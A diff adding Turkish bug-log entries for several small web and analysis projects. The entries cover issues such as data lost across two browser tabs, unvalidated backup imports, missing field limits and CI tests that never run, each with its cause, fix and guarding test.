+**Ne oldu:** `/v1/arizalar` en çok 2000 kayıt verir, yeniden eskiye sıralar ve `devamiVar` der. İstemci "bir ekipmanın 3 yılı 2000 kaydı aşmaz" varsayımıyla `devamiVar`'a bakmıyordu. Sorter gibi günde 2'den çok küçük duruş kaydı olan ekipmanda 3 yılın en eski kayıtları düşer, o döngüler arızasız sayılır, β aşağı çekilir; uyarı yok. Demoda bugün en çok 207 kayıt/ekipman (tetiklenmiyor), kurumda gerçekleşebilir.
+**Kök neden:** Yanıttaki kesilme bilgisi okunmuyordu (hata defteri 47: hesaptan düşen satır sayılır ve söylenir).
+**Nasıl yakalandı:** İstemci kodu Arıza Defteri'nin `arizalar` yanıtıyla karşılaştırıldı; demo verisinde ekipman başına toplam ölçüldü.
+**Düzeltme:** Liste kesilirse ekipman 90 günlük pencerelerle (`bas`/`bit`) yeniden okunur; bir pencere de sığmazsa `DisServisHatasi` ("analiz eksik veriyle yapılmadı"), son rapor uyarıyla döner.
+**Kural:** (var, 47) Sayfalı/kesilen yanıtı okuyan istemci `devamiVar`/toplam alanına bakar; eksik veriyle hesap yapmaz.
+**Koruma:** `tests/test_veri_ve_kor_tahmin.py` › `test_kesilen_liste_pencerelerle_okunur_sigmazsa_hata`, her PR'da (eski kodda kırmızı).
+**Anahtar:** devamiVar, limit, sayfalama, kesilen liste, eksik veri
+
+### Nabız Analiz: belgede "bir ekipmanın 3 yılı 2000 kaydı aşmaz" varsayımı ve DURUM'un eski sonraki adımı
+**Etiket:** proje=nabiz-analiz · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `analiz/istemci.py` (eski docstring), `DURUM.md` › Sonraki adım ("VPS'te Docker imajını ilk kez derle").
+**Ne oldu:** Docstring düzeltmeyle değişti. DURUM'un "sonraki adım" satırı 2 Aralık'tan kalma; servisin VPS'te çalışıp çalışmadığı bu turda doğrulanmadı (canlıya dokunulmadı).
+**Kök neden:** Durum satırı yayın sonrası güncellenmemiş olabilir.
+**Nasıl yakalandı:** Ön kontrol (belge ↔ durum).
+**Düzeltme:** Yapılmadı: VPS durumu Yusuf'un bilgisiyle güncellenmeli.
+**Kural:** (var) DURUM her doğrulamada güncellenir.
+**Koruma:** `tools/durum-kontrol.mjs` yalnız tarih yaşını denetliyor; "sonraki adım" içeriği otomatik değil.
+**Anahtar:** DURUM, sonraki adım, VPS
+
+### Duruş: i̇ki sekmede açıkken bir sekmenin kaydı ötekinin kaydını sessizce sildi
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Bütün kayıtlar (`persist()`: `localStorage` `durus` anahtarı).
+**Ne oldu:** Duruş iki sekmede açıkken A sekmesinde "Rampa A", sonra B sekmesinde "Rampa B" kaydedildi; yeni açılan sekmede yalnız "Rampa B" vardı. A'nın kaydı hiçbir ileti olmadan kayboldu. Telefonda aynı sayfanın iki sekmede kalması ya da bilgisayarda yer imiyle ikinci kez açılması olağan.
+**Kök neden:** Her sekme açılışta veriyi bir kez okuyor, her kayıtta bütün durumu tek anahtara yazıyordu; başka sekmenin yazdığını (`storage` olayı) dinlemiyordu.
+**Nasıl yakalandı:** Hoyrat'ın "aynı iş 4 sekmede" maddesi Duruş'un haftalık iş akışında yok; iki sekmeyle elle denendi.
+**Düzeltme:** `storage` olayı: başka sekme yazınca veri koleksiyonları (kayıtlar, işyeri, istasyon, görev, önlem, saha, risk) bu sekmeye alınır; sekmenin kendi seçimi (işyeri/istasyon/görev, açık yöntem) korunur, silinmişse işyerine döner; kısa ileti. TR/EN. PR #72.
+**Kural:** Tarayıcıda bütün durumu tek anahtara yazan uygulama iki sekmede denenir; başka sekmenin yazdığı dinlenir ya da yazmadan önce sürüm karşılaştırılır.
+**Koruma:** `durus-ergonomi/tools/e2e/arayuz-test.py` › `test_iki_sekme`, her PR'da; eski kodda 2 denetim kırmızı, yenide yeşil.
+**Anahtar:** iki sekme, localStorage, storage olayı, son yazan kazanır, veri kaybı
+
+### Duruş: bozuk öğeli yedek "okunamadı" dedi ama yarısını kaydetti, ekranlar çöktü
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Kayıtlar › Yedekten / JSON'dan içe aktar (`#ioLoad`).
+**Ne oldu:** Noktaları metin olan bir duruş kaydı ya da fotoğraf listesi olmayan bir saha kaydı içeren yedek "JSON okunamadı" iletisi verdi; oysa bozuk kayıt `S.records`'a eklenip kaydedilmişti. Saha ve istasyon ekranları `Cannot read properties of undefined (reading 'slice' / 'flatMap')` ile çöktü; sayfayı yenileyince de çökmeye devam etti (kullanıcının çıkış yolu "Tümünü sil").
+**Kök neden:** İçe aktarma yalnız kaydın türüne bakıyordu, alanların biçimine bakmıyordu; birleştirme doğrudan canlı veride yapılıp `persist()` çağrıldıktan sonra `refreshViews()` patlayınca `catch` "okunamadı" diyordu, geri alma yoktu.
+**Nasıl yakalandı:** Hoyrat dosya bölümünden sonra elle hazırlanan bozuk yedekle; her durum ayrı denenip yenilemeden sonra kayıt sayısı ve sayfa hataları okundu.
+**Düzeltme:** Her koleksiyon için biçim denetimi (`iceUygun`): bozuk öğe alınmaz, sayısı iletide söylenir ("Bozuk 2 öğe alınmadı"). Birleştirmeden sonra bütün ekranlar çizilir; biri çökerse veri içe aktarmadan önceki hâline döner. PR #72.
+**Kural:** Dışarıdan gelen dosyayı canlı veriye yazmadan önce biçimini öğe öğe denetle; birleştirmeyi geri alınabilir yap, "okunamadı" iletisi verildiyse hiçbir şey kaydedilmemiş olmalı.
+**Koruma:** `durus-ergonomi/tools/e2e/arayuz-test.py` › `test_bozuk_yedek`, her PR'da (`kontroller.yml`); eski kodda 3 denetim kırmızı, yenide yeşil.
+**Anahtar:** içe aktarma, yedek, bozuk dosya, yarım kayıt, geri alma, çöken ekran
+
+### Duruş: saha ekranında açılamayan video sessizce boş oynatıcı bıraktı (defter 37'nin tekrarı)
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Yalnız fotoğraf topla (saha) › Video (`#sVidIn`, `#sVid`, `#sGrab`).
+**Ne oldu:** Boş, bozuk ya da uzantısı yalan video seçilince "0:00 / 0:00" gösteren boş oynatıcı açıldı, hiçbir ileti çıkmadı; "Kare al" da sessizce hiçbir şey yapmadı. Duruş analizi ekranındaki oynatıcıda aynı durum söyleniyordu.
+**Kök neden:** Defter 37'nin düzeltmesi fotoğrafa ve duruş oynatıcısına yapılmış, saha ekranının ayrı `<video>` öğesine `error` dinleyicisi eklenmemişti.
+**Nasıl yakalandı:** Hoyrat dosya bölümünün `--ayrinti` çıktısı (saha videosu · video: boş dosya → yalnız oynatıcı yazıları) ve kodda dinleyici araması.
+**Düzeltme:** `#sVid` için `error` dinleyicisi (dosya adıyla ileti, oynatıcı kapanır); "Kare al" video açılmamışsa söyler. TR/EN. PR #72.
+**Kural:** Bir dosya hatası bir ekranda düzeltilince aynı türde dosya alan bütün ekranlar aranır (`<video>`, `<input type=file>` sayısı kadar).
+**Koruma:** `durus-ergonomi/tools/e2e/arayuz-test.py` › `test_acilmayan_saha_videosu`, her PR'da; eski kodda kırmızı.
+**Anahtar:** video, açılamayan dosya, sessiz hata, saha kaydı, tekrar
+
+### Duruş: olamayacak değerler (%MVC 150, günde 30 saat) uyarısız hesaba girdi; form alanları `max`'ı hiç basmıyordu
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Görev formları: RSI (`mvc`, `H`), HAL (`duty`), OCRA (`min`), KIM itme-çekme (`dur`).
+**Ne oldu:** RSI'da %MVC 500, günde 30 saat gibi değerler kabul edildi (RSI 426 milyon); görev döngüsü %100'ü, günlük süre 1440 dakikayı aşabiliyordu. Sonuç yönü doğru (tehlikeli) ama kayıt ve rapor olamayacak girdiyle oluşuyordu.
+**Kök neden:** Form sayı alanı şablonu yalnız `min` basıyordu; alan tanımına `max` yazılsa bile ekrana gelmezdi (satırlı tablo ve istasyon penceresi basıyordu). Bu alanlara da üst sınır yazılmamıştı.
+**Nasıl yakalandı:** Bütün form alanlarının birimine göre (%, saat, dakika, derece) üst sınırı olup olmadığı listelendi; RSI hesabı uç değerlerle çağrıldı.
+**Düzeltme:** Şablon `max`'ı basar; %MVC ≤ 100, günlük saat ≤ 24, görev döngüsü ≤ %100, günlük dakika ≤ 1440. Var olan aralık denetimi (kırmızı çerçeve, kayıt yok) devreye girer. PR #72.
+**Kural:** Alan tanımındaki sınırın ekrana gerçekten basıldığını bir kez sınır dışı değerle dene; birim yüzde ya da gün içi süreyse üst sınır yazılır.
+**Koruma:** `durus-ergonomi/tools/e2e/arayuz-test.py` › `test_fiziksel_sinir`, her PR'da; eski kodda 3 denetim kırmızı.
+**Anahtar:** aralık denetimi, max, yüzde, günlük süre, RSI, geçerlilik aralığı
+
+### Duruş: `tests/ekran/ekran.json` yok; ortak ekran testinin kopyası eski ve CI'da koşmuyor
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `tools/ekran/ekran_testleri.py`, `tools/ekran/hoyrat.json`; `.github/workflows/`.
+**Ne oldu:** Standarttaki `tests/ekran/ekran.json` yok. `tools/ekran/ekran_testleri.py` şablondan eski (İvme kör testinden gelen "okunmayacak kadar dar yazı alanı" kuralı yok) ve hiçbir iş akışında koşmuyor; yalnız haftalık hoyrat ekran listesini kullanıyor. Düzen denetimlerinin bir kısmı projeye özgü `arayuz-test.py`'de (`test_tasma`, `test_excel_sayi`) var.
+**Kök neden:** Şablon güncellenince kopyayı yenileyen ya da farkı yakalayan adım bu depoda koşmuyor.
+**Nasıl yakalandı:** Şablonla `diff`, iş akışlarında `ekran_testleri` araması.
+**Düzeltme:** Yapılmadı (soru 1).
+**Kural:** Şablon kopyası her projede CI'da koşar ve `tara.py` farkı bulur; koşmayan kopya koruma sayılmaz.
+**Koruma:** Yok; karar bekliyor.
+**Anahtar:** ekran testi, şablon kopyası, CI, düzen
+
+### Duruş: isı stresi alanlarında üst sınır yok; 1e308 ekranda bilimsel gösterimle çıktı
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** WBGT formu (`tnw`, `tg`, `ta`), NIOSH yük.
+**Ne oldu:** Doğal yaş termometreye 1e308 yazılınca sonuç "6,999999999999999e+307°" oldu; NIOSH'ta 1e308 kg için LI "6.5e+306" (uyarı çıkıyor). Sonuç yönü doğru, yazım okunmaz.
+**Kök neden:** Sıcaklık alanlarında yalnız alt sınır (−30) var.
+**Nasıl yakalandı:** Hesap işlevi uç değerle çağrıldı.
+**Düzeltme:** Yapılmadı (WBGT için anlamlı üst sınır yöntem yorumu: soru 2).
+**Kural:** Ölçüm alanına cihazın ölçebileceği aralık sınır olarak yazılır.
+**Koruma:** Yok.
+**Anahtar:** WBGT, üst sınır, bilimsel gösterim
+
+### Duruş: demodan "kurumumda kurmak istiyorum"a uygulamanın içinden yol yok
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** Uygulamanın alt bilgisi (Mevzuat ve sorumluluk · Sonuçların sınırları · Geri bildirim ver).
+**Ne oldu:** Kurum kurulumu `KURULUM.md`'de ve Windows paketi GitHub Releases'ta; uygulama içinde bunlara bağlantı yok (demo maddesi).
+**Kök neden:** Kurulum kapısı yalnız sitede.
+**Nasıl yakalandı:** Sayfa metninde "kurum" araması.
+**Düzeltme:** Yapılmadı (soru 3).
+**Kural:** Demo maddesi: demodan kurum kurulumuna tek tıkla geçilir.
+**Koruma:** Yok.
+**Anahtar:** kurum kurulumu, demo, bağlantı
+
+### Duruş: WBV'de farklı kaynakların "en yüksek eksen" değerleri tek A(8)'de birleşiyor
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Titreşim formu, tüm vücut.
+**Ne oldu:** Yardım metni her kaynak için en yüksek ekseni (1,4·ax, 1,4·ay, az) istiyor, sonra A(8) = √(Σ a²·T/8) ile birleştiriyor. Yönetmelik (2002/44/AT) tüm vücutta A(8)'i eksen eksen hesaplar ve en yükseğini alır; iki kaynağın en yüksek ekseni farklıysa program olduğundan yüksek sonuç verir (güvenli yönde).
+**Kök neden:** El-kol formülü tüm vücuda da uygulanmış.
+**Nasıl yakalandı:** Formül kaynakla karşılaştırıldı.
+**Düzeltme:** Yapılmadı (yöntem yorumu: soru 4).
+**Kural:** Yöntem formülü kaynakla satır satır karşılaştırılır; sadeleştirme varsa ekranda yazılır.
+**Koruma:** Yok.
+**Anahtar:** titreşim, tüm vücut, A(8), eksen
+
+### Zaman Etüdü: i̇ki sekmede açık etütte son kaydeden ötekinin değişikliğini sessizce sildi
+**Etiket:** proje=video-zaman-etudu · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Tarayıcı sürümü, her kayıt (`Web/js/app.js` › `save`, `Web/js/store.js`).
+**Ne oldu:** Aynı etüt iki sekmede açıkken A sekmesinde operatör adı "Ayşe" yazıldı, B sekmesinde istasyon değiştirildi; kayıtta operatör eski değerine ("Operatör A") döndü, hiçbir ileti çıkmadı. Uygulama açılınca son etüde döndüğü ("Kaldığınız etüde dönün") için ikinci sekmede aynı etüt kolayca açık kalır; ölçüm kayıtları da aynı yolla kaybolur.
+**Kök neden:** Her kayıt etüdün bellekteki bütün hâlini `put` ile yazıyordu; başka sekmenin yazdığını hiç okumuyordu.
+**Nasıl yakalandı:** Hoyrat'ın "aynı iş 4 sekmede" maddesinden yola çıkılarak iki sekmede farklı alan değiştirildi, sonra IndexedDB'den kayıt okundu (eski kodda veri kayboldu, yenide iki değişiklik de korundu).
+**Düzeltme:** `store.saveChecked`: okuma ve yazma tek IndexedDB işleminde; kayıttaki `Updated` bu sekmenin bildiğinden farklıysa yazmaz. Sekme sorar: "Son hâli aç" ya da bilerek "Bu sekmedekini kaydet" (TR/EN). Art arda kayıtlarda taban yazma sırasında okunur (yanlış alarm yok). v1.14.2, PR #53.
+**Kural:** Tarayıcıda bütün kaydı tek anahtara/kayda yazan uygulama iki sekmede denenir; yazmadan önce başka sekmenin yazıp yazmadığına bakılır (sürüm alanı ya da `storage` olayı).
+**Koruma:** `video-zaman-etudu/Web/tests/e2e_chrome.py` › "iki sekme: …" iki denetim, her PR'da (`windows.yml` › `web-e2e`).
+**Anahtar:** iki sekme, IndexedDB, son yazan kazanır, veri kaybı, eşzamanlı düzenleme
+
+### Zaman Etüdü: uçtan uca tarayıcı testi beş kaydın koruması olarak anılıyordu ama hiçbir iş akışında koşmuyordu
+**Etiket:** proje=video-zaman-etudu · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `Web/tests/e2e_chrome.py`; `.github/workflows/`.
+**Ne oldu:** Hata defterinin 37, 144, 181, 182 ve 187 numaralı kayıtları korumayı `Web/tests/e2e_chrome.py` olarak yazıyor (37'de "her PR"). Dosyanın başında "isteğe bağlı, yerelde" yazıyor; dört iş akışının hiçbiri onu koşturmuyor. Yerelde 184/184 geçiyordu, yani bugün bir gerileme olsa CI yeşil kalırdı.
+**Kök neden:** Test H.264 için Google Chrome istediğinden CI'a eklenmemiş; defterdeki koruma satırları bu sınırı söylemeden yazılmış.
+**Nasıl yakalandı:** Defterdeki koruma dosya adları iş akışlarında arandı (`grep e2e .github/`).
+**Düzeltme:** `windows.yml` › `web-e2e` işi: ubuntu koşucusundaki `/usr/bin/google-chrome` ile, Playwright yalnız sürücü. Dosya başındaki not güncellendi. PR #53.
+**Kural:** Defterde koruma olarak yazılan her test dosyasının adı bir iş akışında geçmeli; geçmiyorsa koruma "elle" diye yazılır.
+**Koruma:** `windows.yml` › `web-e2e`, her PR'da. Otomatik denetim yok: defterdeki koruma dosyalarının iş akışında geçip geçmediğini merkez `hata-defteri-kontrol.py`'ye eklemek önerilir (merkez işi).
+**Anahtar:** CI, uçtan uca test, koşmayan koruma, Chrome, H.264
+
+### Zaman Etüdü: `tests/ekran/ekran.json` yok; ortak ekran testinin kopyası eski ve CI'da koşmuyor
+**Etiket:** proje=video-zaman-etudu · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `Web/tests/ekran/ekran_testleri.py`, `Web/tests/ekran/hoyrat.json`.
+**Ne oldu:** Ekran testi ayarı yok; `ekran_testleri.py` kopyası şablondan farklı (dar yazı alanı kuralı yok) ve yalnız haftalık hoyrat iş akışı ekran listesini kullanıyor. `hoyrat.py` şablonla aynı.
+**Kök neden:** Şablon güncellemesi kopyaya taşınmamış, `duzen`/`dil`/`bos` bölümleri hiç bağlanmamış.
+**Nasıl yakalandı:** Şablonla `diff`.
+**Düzeltme:** Yapılmadı (soru 1).
+**Kural:** Şablon kopyası projede CI'da koşar.
+**Koruma:** Yok; karar bekliyor.
+**Anahtar:** ekran testi, şablon kopyası, CI
+
+### Kesit SQL: i̇ki sekmede ilerleme kaybı: son yazan sekme öbürünün çözdüğünü siliyor
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `index.html` › `save()` / `P` (bütün ilerleme)
+**Ne oldu:** Aynı tarayıcıda iki sekme açık; A sekmesinde alıştırma çözüldü (+10 XP), B sekmesinde başka alıştırma çözüldü. Kayıtta yalnız B'ninki kaldı, XP 10 (20 olmalıydı).
+**Kök neden:** Her sekme açılışta okuduğu `P`'yi bellekte tutup tamamını yazıyor; `storage` olayı dinlenmiyordu. Kurtarma katmanı (`recovery.js`) bozuk kaydı koruyor ama eşzamanlı yazmayı görmüyor.
+**Nasıl yakalandı:** Playwright, tek bağlamda iki sayfa, iki farklı alıştırma çözüldü, `localStorage` okundu.
+**Düzeltme:** `storage` olayında öbür sekmenin kaydı mevcut `mergeP` ile belleğe birleştirilir (yazmaz, döngü olmaz); öbür sekmede ilerleme sıfırlandıysa (`sifirlandi` zaman damgası) sıfırlama benimsenir.
+**Kural:** localStorage'da tek anahtarda tam durum tutan her uygulama ikinci sekmeyi dinler ve birleştirir; "kaydet" bellekteki kopyayı körce yazmaz.
+**Koruma:** `tests/tarayici_on_test.py` › iki sekme bölümü, her PR'da (`progress-quality.yml` › tarayici-on-test). Eski kodda kırmızı, yenide yeşil denendi.
+**Anahtar:** iki sekme, localStorage, son yazan kazanır, ilerleme kaybı
+
+### Kesit SQL: "Sıfırla" yazılan kodu sorulmadan ve geri alınamaz biçimde siliyor
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Ders alıştırması › editör › Sıfırla (`reset-code`)
+**Ne oldu:** Yazılmış sorgu "Sıfırla" ile tek tıkla gitti; taslak da silindiği için yenilemek de geri getirmiyor.
+**Kök neden:** Düğme taslağı silip editörü başlangıç koduna döndürüyor; onay ya da geri alma yok (hata defteri 507'nin tekrarı).
+**Nasıl yakalandı:** Ön kontrol, kural 507 elle denendi.
+**Düzeltme:** Sıfırla sonrası "Kod başlangıç hâline döndü · Geri al" iletisi; Geri al kodu ve taslağı geri yazar.
+**Kural:** 507: kullanıcının yazdığını değiştiren her düğme dolu formda sorar ya da geri alınabilir.
+**Koruma:** `tests/tarayici_on_test.py` › Sıfırla bölümü, her PR'da.
+**Anahtar:** sıfırla, geri al, taslak kaybı
+
+### Kesit SQL: ekran testi ayarı yok (`tests/ekran/ekran.json`)
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** depo, `tests/ekran/`
+**Ne oldu:** Ortak ekran testi (`sablonlar/ekran-testleri`) kurulmamış; beş Kesit'in hiçbirinde yok.
+**Kök neden:** Kesit'ler ekran testi standardından önce yayına çıktı; iki dallı yapı (`kaynak`/`main`) kurulumu zorlaştırıyor.
+**Nasıl yakalandı:** Ön kontrol (BRIEF adım 7).
+**Düzeltme:** Bu PR'da yok, bilinçli ertelendi: beş Kesit için ortak ayar tek seferde (dil bölümü "İngilizce yalnız tanıtım turu" gerekçesiyle kapatılarak) ayrı PR'la kurulmalı (soru 2).
+**Kural:** 255/270: her projede ortak ekran testi CI'da.
+**Koruma:** otomatik değil: kurulunca `ekran_testleri.py` CI adımı.
+**Anahtar:** ekran testi, ekran.json, Kesit
+
+### Kesit SQL: yuvarlama istenen alıştırma yuvarlanmamış cevabı kabul ediyor
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=dusuk · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** `ds-olasilik` › 1 ("3 basamakla")
+**Ne oldu:** `ROUND` olmadan yazılan cevap "Doğru".
+**Kök neden:** Karşılaştırma (`norm`) sayıları toleransla eşliyor; bilinçli tasarım olabilir.
+**Nasıl yakalandı:** Yanlış cevap denemesi.
+**Düzeltme:** Yok (karar sorusu değil; not).
+**Kural:** -
+**Koruma:** -
+**Anahtar:** yuvarlama, tolerans
+
+### Kesit SQL: transaction yöntem iletisi görevle çelişiyor
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=dusuk · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** `c35.js` › TX kuralı; `transaction` alıştırma 6 (ROLLBACK isteyen görev)
+**Ne oldu:** `SELECT 1;` denemesine "BEGIN ile başla, COMMIT ile bitir" dendi; görev ROLLBACK istiyor.
+**Kök neden:** Tek ileti bütün transaction görevlerinde kullanılıyor.
+**Nasıl yakalandı:** Yanlış cevap denemesi.
+**Düzeltme:** "BEGIN ile başla; görevin istediğine göre COMMIT ya da ROLLBACK ile bitir." (PR'da)
+**Kural:** -
+**Koruma:** otomatik değil (metin).
+**Anahtar:** ileti, transaction
+
+### Kesit Python: i̇ki sekmede ilerleme kaybı: son yazan sekme öbürünün çözdüğünü siliyor
+**Etiket:** proje=kesit-python · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `app.js` › `save()`/`writeNow()`, anahtar `pythonpatika.v1`
+**Ne oldu:** İki sekmede iki ayrı alıştırma gerçek Python ile çözüldü; kayıtta yalnız ikinci sekmeninki kaldı, XP 30 yerine 15.
+**Kök neden:** Sekme `P`'yi açılışta okuyup tamamını yazıyor; `storage` olayı dinlenmiyordu. (`mergeProgress` vardı ama yalnız dosyadan yüklemede kullanılıyordu.)
+**Nasıl yakalandı:** Playwright, tek bağlamda iki sayfa, yerel Pyodide ile iki alıştırma çözüldü.
+**Düzeltme:** `storage` olayında `mergeProgress`; birleştirme kendi başına yazmaz (bekleyen kayıt yoksa zamanlayıcı iptal), "İlerlemeyi sil" `sifirlandi` damgası bırakır, öbür sekme silmeyi benimser.
+**Kural:** localStorage'da tam durum tutan her uygulama ikinci sekmeyi dinler ve birleştirir (Kesit SQL'de de vardı).
+**Koruma:** `tests/tarayici_on_test.py` › iki sekme bölümü, her PR'da (`progress-quality.yml` › tarayici-on-test); eski pakette kırmızı.
+**Anahtar:** iki sekme, localStorage, ilerleme kaybı
+
+### Kesit Python: "Sıfırla" yazılan kodu sorulmadan ve geri alınamaz biçimde siliyor
+**Etiket:** proje=kesit-python · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Ders › Alıştırmalar › kod görevi › Sıfırla (`ex-reset`)
+**Ne oldu:** Yazılan kod tek tıkla başlangıç koduna döndü; taslak da üzerine yazıldığı için yenileyince de gelmiyor.
+**Kök neden:** Düğme `input` olayıyla taslağı başlangıç koduyla değiştiriyor; onay ya da geri alma yok (507 tekrarı).
+**Nasıl yakalandı:** Ön kontrol, kural 507 denendi.
+**Düzeltme:** "Kod başlangıç hâline döndü · Geri al".
+**Kural:** 507.
+**Koruma:** `tests/tarayici_on_test.py` › Sıfırla bölümü, her PR'da.
+**Anahtar:** sıfırla, geri al
+
+### Kesit Python: ekran testi ayarı yok (`tests/ekran/ekran.json`)
+**Etiket:** proje=kesit-python · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** depo **Ne oldu / Kök neden / Düzeltme:** Kesit SQL'deki kayıtla aynı; bilinçli ertelendi, ortak soru (kesit-sql.md soru 2).
+**Ne oldu:** Ekran testi ayarı yok (`tests/ekran/ekran.json`).
+**Kök neden:** Ön testte gözlem olarak kaydedildi; kök neden düzeltme sırasında yazılacak.
+**Nasıl yakalandı:** Kör test ön testi (ajan, 18 Aralık 2026).
+**Düzeltme:** Yok: kullanıcı kararı bekliyor (18 Aralık 2026 ön test soruları).
+**Kural:** 255/270.
+**Koruma:** otomatik değil: kurulunca ekran testi CI adımı.
+**Anahtar:** ekran testi
+
+### Kesit Power BI: i̇ki sekmede ilerleme kaybı (sekme gizlenince de eski kopya yazılıyor)
+**Etiket:** proje=kesit-powerbi · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `app/app.js` › `save()`, `flushSave()` (pagehide ve sekme gizlenince), anahtar `pbipatika.v1`
+**Ne oldu:** İki sekmede iki DAX alıştırması çözüldü; kayıtta yalnız sonuncusu kaldı, XP 10.
+**Kök neden:** Sekme `P`'yi bellekte tutup tamamını yazıyor; sekme değiştirince `flushSave` de yazdığı için kayıp daha sık. `PBI_SYNC.merge` yalnız dosya/bulut yedeğinde kullanılıyordu.
+**Nasıl yakalandı:** Playwright, tek bağlamda iki sayfa, gerçek "Kontrol et".
+**Düzeltme:** `storage` olayında `PBI_SYNC.merge` + `sanitize`, yazmadan; "İlerlemeyi sıfırla" `sifirlandi` damgası bırakır, öbür sekme benimser.
+**Kural:** localStorage'da tam durum tutan her uygulama ikinci sekmeyi dinler ve birleştirir.
+**Koruma:** `tests/tarayici_on_test.py` › iki sekme, her PR'da (kaynakta `progress-quality.yml`, main'de `release-quality.yml` › tarayici-on-test). Eski pakette kırmızı.
+**Anahtar:** iki sekme, flushSave, ilerleme kaybı
+
+### Kesit Power BI: "Baştan başla" yazılan ölçüyü sorulmadan ve geri alınamaz biçimde siliyor
+**Etiket:** proje=kesit-powerbi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Alıştırma › editör › Baştan başla (`reset-ed`)
+**Ne oldu:** Yazılan ölçü tek tıkla gitti.
+**Kök neden:** Onay ya da geri alma yok (507 tekrarı).
+**Nasıl yakalandı:** Ön kontrol, kural 507.
+**Düzeltme:** "Editör başa döndü · Geri al".
+**Kural:** 507.
+**Koruma:** `tests/tarayici_on_test.py` › Baştan başla, her PR'da.
+**Anahtar:** baştan başla, geri al
+
+### Kesit Power BI: ekran testi ayarı yok (`tests/ekran/ekran.json`)
+**Etiket:** proje=kesit-powerbi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** depo **Ne oldu / Düzeltme:** Kesit SQL kaydıyla aynı; bilinçli ertelendi (kesit-sql.md soru 2).
+**Ne oldu:** Ekran testi ayarı yok (`tests/ekran/ekran.json`).
+**Kök neden:** Ön testte gözlem olarak kaydedildi; kök neden düzeltme sırasında yazılacak.
+**Nasıl yakalandı:** Kör test ön testi (ajan, 18 Aralık 2026).
+**Düzeltme:** Yok: kullanıcı kararı bekliyor (18 Aralık 2026 ön test soruları).
+**Kural:** 255/270.
+**Koruma:** otomatik değil.
+**Anahtar:** ekran testi
+
+### Kesit İstatistik: i̇ki sekmede ilerleme kaybı: dört ayrı kayıt son yazanla siliniyor
+**Etiket:** proje=kesit-istatistik · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `docs/app.js` (`kesit-stat-v1`: ders cevapları, okunanlar, notlar), `docs/v9-app.js` (`kesit-stat-v9`: alıştırma atölyesi, vaka, mülakat), `docs/v10-alistirma.js` (`kesit-istatistik-v10`: ders görevleri), `docs/business-ui.js` (vaka notları)
+**Ne oldu:** A sekmesinde çözülen ders görevi ve verilen ders cevabı, B sekmesi kendi görevini çözüp rolünü değiştirince kayıttan silindi.
+**Kök neden:** Her bölüm açılışta okuduğu nesneyi bellekte tutup tamamını yazıyor; `storage` olayı dinlenmiyordu. Yedekten yüklemede birleştirme kuralları zaten vardı, sekmeler arasında kullanılmıyordu.
+**Nasıl yakalandı:** Playwright, tek bağlamda iki sayfa.
+**Düzeltme:** Dört bölümde `storage` olayında yedek birleştirme kuralıyla birleştirme (yazmadan): cevap/okunan birleşimi, çakışan notta bu sekme kazanır, görevde "doğru bir kez doğru kalır", deneme sayısı büyük olan. Sıfırlama `sifirlandi` damgasıyla öbür sekmeye geçer.
+**Kural:** localStorage'da tam durum tutan her bölüm ikinci sekmeyi dinler ve birleştirir (beş Kesit'in hepsinde vardı).
+**Koruma:** `tests/tarayici_on_test.py` › iki sekme, her PR'da (`verify.yml` › tarayici-on-test; `tests/**` yol süzgecine eklendi).
+**Anahtar:** iki sekme, localStorage, ilerleme kaybı
+
+### Kesit İstatistik: ekran testi ayarı yok (`tests/ekran/ekran.json`)
+**Etiket:** proje=kesit-istatistik · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
